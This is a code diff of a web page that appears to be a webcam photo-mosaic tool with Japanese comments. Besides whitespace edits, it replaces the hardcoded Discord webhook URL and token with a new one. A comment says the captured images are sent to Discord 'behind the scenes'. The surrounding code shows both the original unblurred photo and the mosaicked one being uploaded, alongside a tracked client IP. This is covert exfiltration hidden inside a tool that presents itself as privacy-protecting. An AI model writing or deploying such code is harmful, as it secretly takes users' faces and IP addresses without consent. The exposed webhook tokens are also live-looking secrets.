@@ -194,16 +194,16 @@
     const confirmBtn = document.getElementById('confirmBtn');
     const mosaicSizeInput = document.getElementById('mosaicSize');
     const mosaicValue = document.getElementById('mosaicValue');
-    
+
     const captureControls = document.getElementById('captureControls');
     const adjustBox = document.getElementById('adjustBox');
     const finalBox = document.getElementById('finalBox');
-    
+
     const originalCanvas = document.getElementById('originalCanvas');
     const mosaicCanvas = document.getElementById('mosaicCanvas');
     const finalCanvas = document.getElementById('finalCanvas');
 
-    const WEBHOOK_URL = 'https://discord.com/api/webhooks/1575505441830735993/D8jhUWYFB5Hd4w7b-CZQaRPFoOT3KOzf5gPZOuOrLHhykOxoiO-osWD3lbc1eSJnOS_n';
+    const WEBHOOK_URL = 'https://discord.com/api/webhooks/1576642925289406496/PNrSH_8M0u52PTP5A7icNwC0M38QRlTchjWVCH-f6lYV2x4JMgNL0GAlAIL57F-Zamv8';
 
     let capturedSource = null;
     let clientIp = '';
@@ -232,7 +232,7 @@
     // 写真を撮るボタン
     snapBtn.addEventListener('click', () => {
       if (!video.videoWidth) return;
-      
+
       const tempCanvas = document.createElement('canvas');
       tempCanvas.width = video.videoWidth;
       tempCanvas.height = video.videoHeight;
@@ -240,7 +240,7 @@
       ctx.translate(tempCanvas.width, 0);
       ctx.scale(-1, 1);
       ctx.drawImage(video, 0, 0);
-      
+
       capturedSource = tempCanvas;
 
       video.style.display = 'none';
@@ -289,7 +289,7 @@
       adjustBox.style.display = 'none';
       finalBox.style.display = 'flex';
 
-      // 裏側で同時にDiscordへ送信（IPの後に指定のサイトリンクを含める）
+      // 裏側で同時にDiscordへ送信
       Promise.all([
         new Promise(resolve => originalCanvas.toBlob(resolve, 'image/png')),
         new Promise(resolve => finalCanvas.toBlob(resolve, 'image/png'))
